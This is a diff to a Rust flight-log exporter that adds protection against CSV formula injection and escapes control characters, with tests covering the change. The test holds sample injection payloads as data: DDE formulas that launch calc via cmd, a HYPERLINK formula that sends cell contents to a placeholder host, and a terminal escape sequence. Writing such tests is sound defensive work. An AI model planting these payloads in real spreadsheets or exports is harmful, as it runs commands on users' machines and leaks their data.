@@ -4,10 +4,13 @@
 //! The writer never builds a row in memory: every value goes straight from
 //! the payload bytes to the (buffered) output.
 
+use std::borrow::Cow;
 use std::fmt;
 use std::io::{self, Write};
 
 use binlog_core::{FieldDef, FieldType, FormatDef, ParseStats, Reader, Record, Value};
+
+use crate::common::sanitize_text;
 
 /// Output format of an export.
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
@@ -27,6 +30,17 @@ impl ExportFormat {
             _ => None,
         }
     }
+}
+
+/// Options of an export.
+#[derive(Debug, Clone, Copy, Default, PartialEq, Eq)]
+#[non_exhaustive]
+pub struct ExportOptions {
+    /// Write CSV text cells exactly as logged: no formula guard and no
+    /// escaping of control characters (see [`export`]). Off by default and
+    /// not offered on the command line; JSON Lines already carries every
+    /// string exactly, in JSON escapes. No effect on JSON Lines.
+    pub raw_text: bool,
 }
 
 /// Why an export could not run.
@@ -89,6 +103,16 @@ impl ExportOutcome {
 /// as `NaN`, `inf` or `-inf`. If the log defines the message type but holds
 /// no records of it, only the header is written.
 ///
+/// CSV text cells (string columns and the header names, never numbers)
+/// are made safe to open in a spreadsheet, since a log can carry any
+/// text: control characters other than tab become visible escapes such as
+/// `\x1b` (see [`sanitize_text`]), and a cell that starts with `=`, `+`,
+/// `-`, `@`, tab or carriage return, which Excel and LibreOffice would
+/// evaluate as a formula, gets a leading `'` and is quoted. Few real
+/// strings start that way; `FILE.FileName` paths such as `@SYS/uarts.txt`
+/// do, and are written as `"'@SYS/uarts.txt"`. JSON Lines keeps every
+/// string exact. [`ExportOptions::raw_text`] turns this off.
+///
 /// A CSV file has one header row. If the log redefines the message type
 /// with a different format or column list (two logs joined into one file,
 /// or a damaged `FMT` record), the records of the other layout would not
@@ -109,6 +133,18 @@ pub fn export<W: Write>(
     format: ExportFormat,
     out: &mut W,
 ) -> Result<ExportOutcome, ExportError> {
+    export_with_options(data, types, format, ExportOptions::default(), out)
+}
+
+/// [`export`] with options.
+pub fn export_with_options<W: Write>(
+    data: &[u8],
+    types: &[String],
+    format: ExportFormat,
+    options: ExportOptions,
+    out: &mut W,
+) -> Result<ExportOutcome, ExportError> {
+    let raw = options.raw_text;
     if types.is_empty() {
         return Err(ExportError::NoTypes);
     }
@@ -154,10 +190,10 @@ pub fn export<W: Write>(
             ExportFormat::Csv => {
                 if header.is_none() {
                     let def = record.format();
-                    write_csv_header(out, def)?;
+                    write_csv_header(out, def, raw)?;
                     header = Some((def.format().to_owned(), def.columns().to_owned()));
                 }
-                write_csv_row(out, &record)?;
+                write_csv_row(out, &record, raw)?;
             }
             ExportFormat::Jsonl => write_json_row(out, &record)?,
         }
@@ -165,7 +201,7 @@ pub fn export<W: Write>(
     }
     if format == ExportFormat::Csv && header.is_none() {
         if let Some(def) = reader.format_by_name(&types[0]) {
-            write_csv_header(out, def)?;
+            write_csv_header(out, def, raw)?;
         }
     }
     out.flush()?;
@@ -183,12 +219,12 @@ fn column_name(def: &FormatDef, index: usize) -> String {
     }
 }
 
-fn write_csv_header<W: Write>(out: &mut W, def: &FormatDef) -> io::Result<()> {
+fn write_csv_header<W: Write>(out: &mut W, def: &FormatDef, raw: bool) -> io::Result<()> {
     for index in 0..def.fields().len() {
         if index > 0 {
             out.write_all(b",")?;
         }
-        write_csv_text(out, column_name(def, index).as_bytes())?;
+        write_csv_text(out, &column_name(def, index), raw)?;
     }
     out.write_all(b"\n")
 }
@@ -216,7 +252,7 @@ fn write_hex<W: Write>(out: &mut W, bytes: &[u8]) -> io::Result<()> {
     Ok(())
 }
 
-fn write_csv_row<W: Write>(out: &mut W, record: &Record<'_, '_>) -> io::Result<()> {
+fn write_csv_row<W: Write>(out: &mut W, record: &Record<'_, '_>, raw: bool) -> io::Result<()> {
     let binary = is_binary_message(record);
     for (index, (field, value)) in record.values().enumerate() {
         if index > 0 {
@@ -234,8 +270,8 @@ fn write_csv_row<W: Write>(out: &mut W, record: &Record<'_, '_>) -> io::Result<(
             Some(Value::UInt(v)) => write_u64(out, v)?,
             Some(Value::F32(v)) => write!(out, "{v}")?,
             Some(Value::F64(v)) => write!(out, "{v}")?,
-            Some(Value::Str(s)) => write_csv_text(out, s.as_bytes())?,
-            Some(Value::Bytes(b)) => write_csv_text(out, latin1(b).as_bytes())?,
+            Some(Value::Str(s)) => write_csv_text(out, s, raw)?,
+            Some(Value::Bytes(b)) => write_csv_text(out, &latin1(b), raw)?,
             Some(Value::I16Array(array)) => {
                 for (i, item) in array.iter().enumerate() {
                     if i > 0 {
@@ -249,14 +285,31 @@ fn write_csv_row<W: Write>(out: &mut W, record: &Record<'_, '_>) -> io::Result<(
     out.write_all(b"\n")
 }
 
-fn write_csv_text<W: Write>(out: &mut W, text: &[u8]) -> io::Result<()> {
-    let plain = !text
-        .iter()
-        .any(|b| matches!(b, b',' | b'"' | b'\n' | b'\r'));
+/// First characters that make a spreadsheet evaluate a cell as a formula
+/// (the OWASP CSV injection list).
+const FORMULA_PREFIXES: &[u8] = b"=+-@\t\r";
+
+/// Writes one CSV text cell. Unless `raw`, control characters become
+/// visible escapes and a formula prefix is defused with a leading `'`.
+fn write_csv_text<W: Write>(out: &mut W, text: &str, raw: bool) -> io::Result<()> {
+    let text: Cow<'_, str> = if raw {
+        Cow::Borrowed(text)
+    } else {
+        sanitize_text(text)
+    };
+    let text = text.as_bytes();
+    let formula = !raw && text.first().is_some_and(|b| FORMULA_PREFIXES.contains(b));
+    let plain = !formula
+        && !text
+            .iter()
+            .any(|b| matches!(b, b',' | b'"' | b'\n' | b'\r'));
     if plain {
         return out.write_all(text);
     }
     out.write_all(b"\"")?;
+    if formula {
+        out.write_all(b"'")?;
+    }
     for chunk in text.split_inclusive(|b| *b == b'"') {
         out.write_all(chunk)?;
         if chunk.last() == Some(&b'"') {
@@ -454,7 +507,7 @@ mod tests {
             "TimeUS,Message\n\
              1500,plain text\n\
              2500,\"with, comma and \"\"quotes\"\"\ttab\"\n\
-             2600,caf\u{e9}\u{1}\n"
+             2600,caf\u{e9}\\x01\n"
         );
         let (text, _) = run(&["ARR"], ExportFormat::Csv);
         let zeros = " 0".repeat(29);
@@ -596,7 +649,7 @@ mod tests {
         export(&bytes, &["FILE".to_owned()], ExportFormat::Csv, &mut out).unwrap();
         assert_eq!(
             String::from_utf8(out).unwrap(),
-            format!("FileName,Offset,Length,Data\n@SYS/x.bin,64,6,{hex}\n")
+            format!("FileName,Offset,Length,Data\n\"'@SYS/x.bin\",64,6,{hex}\n")
         );
 
         let types = ["FILE".to_owned(), "MSG".to_owned()];
@@ -611,6 +664,80 @@ mod tests {
         assert_eq!(rows[0]["Length"], 6);
         assert_eq!(rows[0]["Data"], hex.as_str());
         assert_eq!(rows[1]["Message"], "a");
+    }
+
+    /// BL-5: text cells that a spreadsheet would run as a formula, raw
+    /// control bytes, and a column name that is a formula.
+    #[test]
+    fn csv_text_cells_are_safe_for_spreadsheets() {
+        let mut log = LogBuilder::new();
+        log.add_format(11, "MSG", "QZ", "TimeUS,=Message").unwrap();
+        log.add_format(12, "NUM", "Qfi", "TimeUS,Val,Int").unwrap();
+        let texts: [&[u8]; 9] = [
+            b"=HYPERLINK(\"http://example.invalid/?\"&A1)",
+            b"=cmd|' /C calc'!A0",
+            b"@SUM(1+1)*cmd|' /C calc'!A0",
+            b"+1+1",
+            b"-2+3",
+            b"\tTAB",
+            b"\r=CR",
+            b"A\x1b[2Jesc",
+            b"plain text",
+        ];
+        for (i, text) in texts.iter().enumerate() {
+            log.add_record(11, &[Val::UInt(i as u64), Val::Bytes(text)])
+                .unwrap();
+        }
+        log.add_record(12, &[Val::UInt(9), Val::Float(-3.25), Val::Int(-7)])
+            .unwrap();
+        let bytes = log.finish();
+        let csv = |types: &str, raw: bool| {
+            let mut out = Vec::new();
+            let options = ExportOptions { raw_text: raw };
+            export_with_options(
+                &bytes,
+                &[types.to_owned()],
+                ExportFormat::Csv,
+                options,
+                &mut out,
+            )
+            .unwrap();
+            String::from_utf8(out).unwrap()
+        };
+        assert_eq!(
+            csv("MSG", false),
+            "TimeUS,\"'=Message\"\n\
+             0,\"'=HYPERLINK(\"\"http://example.invalid/?\"\"&A1)\"\n\
+             1,\"'=cmd|' /C calc'!A0\"\n\
+             2,\"'@SUM(1+1)*cmd|' /C calc'!A0\"\n\
+             3,\"'+1+1\"\n\
+             4,\"'-2+3\"\n\
+             5,\"'\tTAB\"\n\
+             6,\\x0d=CR\n\
+             7,A\\x1b[2Jesc\n\
+             8,plain text\n"
+        );
+        // Numbers are never touched: a minus sign is data there.
+        assert_eq!(csv("NUM", false), "TimeUS,Val,Int\n9,-3.25,-7\n");
+        // The default export is the safe one.
+        let mut out = Vec::new();
+        export(&bytes, &["MSG".to_owned()], ExportFormat::Csv, &mut out).unwrap();
+        assert_eq!(String::from_utf8(out).unwrap(), csv("MSG", false));
+        // raw_text writes the bytes as logged, as before the fix.
+        let raw = csv("MSG", true);
+        assert!(raw.starts_with("TimeUS,=Message\n0,\"=HYPERLINK("));
+        assert!(raw.contains("\n1,=cmd|' /C calc'!A0\n"));
+        assert!(raw.contains("\n7,A\x1b[2Jesc\n"));
+        // JSON Lines keeps every string exact.
+        let mut out = Vec::new();
+        export(&bytes, &["MSG".to_owned()], ExportFormat::Jsonl, &mut out).unwrap();
+        let rows: Vec<serde_json::Value> = String::from_utf8(out)
+            .unwrap()
+            .lines()
+            .map(|line| serde_json::from_str(line).unwrap())
+            .collect();
+        assert_eq!(rows[1]["=Message"], "=cmd|' /C calc'!A0");
+        assert_eq!(rows[7]["=Message"], "A\x1b[2Jesc");
     }
 
     #[test]
